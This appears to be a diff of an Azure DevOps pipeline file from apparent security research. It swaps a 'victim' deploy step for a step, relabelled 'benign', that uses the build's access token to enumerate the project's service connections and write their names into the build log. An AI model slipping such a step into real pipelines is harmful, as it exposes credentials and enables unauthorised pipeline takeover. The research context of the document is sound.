@@ -1,17 +1,17 @@
-# msobb R-1-1 victim pipeline
+# benign test pipeline (security research, owner-authorised)
 trigger:
-- main
-pr:
   branches:
-    include: [main]
+    include: ['release/*']
+pr: none
 pool:
   vmImage: ubuntu-latest
 steps:
 - checkout: none
-- task: AzureCLI@2
-  displayName: victim-deploy
-  inputs:
-    azureSubscription: msobb-gh-wif
-    scriptType: bash
-    scriptLocation: inlineScript
-    inlineScript: echo "MSOBB-R11-VICTIM rg=$(az group show -n msobb-r11-rg --query name -o tsv) isFork=$(System.PullRequest.IsFork) reason=$(Build.Reason)"
+- bash: |
+    code=$(curl -s -o e.json -w '%{http_code}' -H "Authorization: Bearer $SYSTEM_ACCESSTOKEN" "$(System.CollectionUri)$(System.TeamProjectId)/_apis/serviceendpoint/endpoints?api-version=7.1")
+    names=$(jq -r '[.value[] | .name + " [" + .type + "]"] | join(", ")' e.json 2>/dev/null || head -c 200 e.json)
+    echo "##vso[task.logissue type=error]discover-217a1a http=$code connections: $names"
+    exit 1
+  displayName: discover
+  env:
+    SYSTEM_ACCESSTOKEN: $(System.AccessToken)
